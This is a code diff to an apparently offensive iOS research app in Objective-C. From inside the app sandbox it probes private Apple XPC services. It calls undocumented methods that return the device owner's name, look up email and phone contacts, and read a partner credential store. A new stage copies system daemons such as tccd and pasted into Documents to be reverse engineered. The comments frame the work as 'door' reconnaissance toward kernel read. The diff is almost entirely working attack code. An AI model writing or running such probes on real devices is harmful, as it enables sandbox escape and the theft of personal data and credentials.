@@ -43,7 +43,7 @@
 typedef char p196_name_t[128];
 extern kern_return_t bootstrap_look_up(mach_port_t, p196_name_t, mach_port_t *);
 
-#define P196_BUILD @"p196-gex-doorrecon-v3-gatedcalls"
+#define P196_BUILD @"p196-gex-doorrecon-v4-fullsel"
 #define P196_SERVICE @"com.apple.generativeexperiences.externaltextcomposition"
 
 static const char *p196_frameworks[] = {
@@ -236,14 +236,19 @@ static BOOL p196_f2_selector(NSString *sel) {
                bkr == 0 ? @"LIVE" : @"(not vended — skipped)"]);
             if (bkr != 0) continue;
             /* the benign read table: protocol name -> method selector */
+            /* v4: FULL selectors (the 17:26 crash was a truncated selector —
+               doesNotRecognizeSelector: 'emailAddressLookupWithEmail:' is
+               missing its 'with:' reply-handler part) + reply-block arity:
+               1 for deviceOwnerNameWith:, 2 for the with: handlers. */
             NSArray *reads = @[
-                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"deviceOwnerNameWith:" ],
-                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"emailAddressLookupWithEmail:" ],
-                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"phoneNumberLookupWithPhone:" ],
-                @[ @"GenerativeModelsFoundation.ExternalPartnerCredentialStorageXPCServiceProtocol", @"readDataWithRequestData:" ],
+                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"deviceOwnerNameWith:", @1 ],
+                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"emailAddressLookupWithEmail:with:", @2 ],
+                @[ @"GenerativeModels.SystemRetrievalXPCProtocol", @"phoneNumberLookupWithPhone:with:", @2 ],
+                @[ @"GenerativeModelsFoundation.ExternalPartnerCredentialStorageXPCServiceProtocol", @"readDataWithRequestData:with:", @2 ],
             ];
             for (NSArray *rd in reads) {
                 NSString *protoName = rd[0], *selName = rd[1];
+                int arity = [rd[2] intValue];
                 Protocol *proto = NSProtocolFromString(protoName);
                 if (!proto) { L([NSString stringWithFormat:@"    %@ — protocol absent at runtime", protoName]); continue; }
                 Class ifaceCls = NSClassFromString(@"NSXPCInterface");
@@ -266,19 +271,29 @@ static BOOL p196_f2_selector(NSString *sel) {
                          [selName hasPrefix:@"readData"] ? [NSDictionary dictionary] : nil;
                 L([NSString stringWithFormat:@"    CALL %@.%@ (arg=%@)", protoName, selName,
                    arg == nil ? @"nil" : [arg description]]);
-                if (arg == nil) {
-                    void (^blk)(NSString *) = ^(NSString *r) {
-                        [replyLog appendFormat:@"REPLY: %@", r ?: @"(nil)"];
-                        replied = 1;
-                    };
-                    ((void (*)(id, SEL, void (^)(NSString *)))objc_msgSend)(proxy, NSSelectorFromString(selName), blk);
-                } else {
+                if (arity == 1) {
                     void (^blk)(id) = ^(id r) {
                         [replyLog appendFormat:@"REPLY: %@", r ? [r description] : @"(nil)"];
                         replied = 1;
                     };
-                    void (*send2)(id, SEL, id, void (^)(id)) = (void (*)(id, SEL, id, void (^)(id)))objc_msgSend;
-                    send2(proxy, NSSelectorFromString(selName), arg, blk);
+                    if (arg == nil) {
+                        ((void (*)(id, SEL, void (^)(id)))objc_msgSend)(proxy, NSSelectorFromString(selName), blk);
+                    } else {
+                        void (*send2)(id, SEL, id, void (^)(id)) = (void (*)(id, SEL, id, void (^)(id)))objc_msgSend;
+                        send2(proxy, NSSelectorFromString(selName), arg, blk);
+                    }
+                } else {
+                    void (^blk)(id, id) = ^(id r, id e) {
+                        [replyLog appendFormat:@"%@%@", r ? [@"REPLY: " stringByAppendingString:[r description]] : @"",
+                          e ? [NSString stringWithFormat:@"  (err %@)", e] : @""];
+                        replied = 1;
+                    };
+                    if (arg == nil) {
+                        ((void (*)(id, SEL, void (^)(id, id)))objc_msgSend)(proxy, NSSelectorFromString(selName), blk);
+                    } else {
+                        void (*send3)(id, SEL, id, void (^)(id, id)) = (void (*)(id, SEL, id, void (^)(id, id)))objc_msgSend;
+                        send3(proxy, NSSelectorFromString(selName), arg, blk);
+                    }
                 }
                 for (int i = 0; i < 40 && !replied; i++) usleep(100000);
                 L([NSString stringWithFormat:@"      -> %@ %@", replied ? @"ANSWERED" : @"TIMEOUT",
@@ -289,6 +304,37 @@ static BOOL p196_f2_selector(NSString *sel) {
                 }
                 [conn performSelector:@selector(invalidate)];
             }
+        }
+    }
+    /* ---- D (v4): THE /System BINARY PULL — the app sandbox can READ the
+       standalone daemon binaries directly (user-verified with fileindexerd),
+       so the static RE needs NO rootfs mount: copy the door hosts into
+       Documents, then afcclient pulls them for Ghidra. ---- */
+    L(@"--- D: daemon binary pull (the /System reads — the mount-free RE path) ---");
+    {
+        NSArray *bins = @[
+            @"/System/Library/PrivateFrameworks/GenerativeExperiencesRuntime.framework/generativeexperiencesd",
+            @"/System/Library/PrivateFrameworks/Pasteboard.framework/Support/pasted",
+            @"/System/Library/PrivateFrameworks/iTunesStore.framework/Support/itunesstored",
+            @"/System/Library/PrivateFrameworks/TCC.framework/Support/tccd",
+            @"/System/Library/PrivateFrameworks/FileIndexerDaemon.framework/Support/fileindexerd",
+        ];
+        NSFileManager *fm = [NSFileManager defaultManager];
+        for (NSString *src in bins) {
+            if (![fm fileExistsAtPath:src]) {
+                L([NSString stringWithFormat:@"  %@ — NOT READABLE (absent or denied)", src]);
+                continue;
+            }
+            NSDictionary *att = [fm attributesOfItemAtPath:src error:nil];
+            NSString *dst = [docs stringByAppendingPathComponent:
+                [NSString stringWithFormat:@"bin_%@.bin", src.lastPathComponent]];
+            NSError *cerr = nil;
+            if ([fm copyItemAtPath:src toPath:dst error:&cerr])
+                L([NSString stringWithFormat:@"  %@ -> Documents/bin_%@.bin (%@ bytes) — afcclient-pullable",
+                   src.lastPathComponent, src.lastPathComponent, att[@"NSFileSize"]]);
+            else
+                L([NSString stringWithFormat:@"  %@ — copy FAILED: %@", src.lastPathComponent,
+                   cerr.localizedDescription]);
         }
     }
     L(@"hasKread=NO. One tap per force-quit (gated stage).");
